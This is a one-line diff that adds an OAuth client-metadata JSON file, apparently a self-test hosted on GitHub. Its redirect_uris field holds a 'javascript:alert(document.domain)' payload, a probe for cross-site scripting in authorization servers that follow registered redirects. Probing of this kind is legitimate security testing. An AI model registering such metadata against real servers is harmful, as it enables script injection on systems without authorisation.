@@ -1,0 +1,1 @@
+{"client_id": "https://raw.githubusercontent.com/uwongndesobgt-netizen/owntest-cimd-20261219/main/cimd.json", "client_name": "owntest-cimd", "redirect_uris": ["javascript:alert(document.domain)"], "grant_types": ["authorization_code", "refresh_token"], "response_types": ["code"], "token_endpoint_auth_method": "none"}
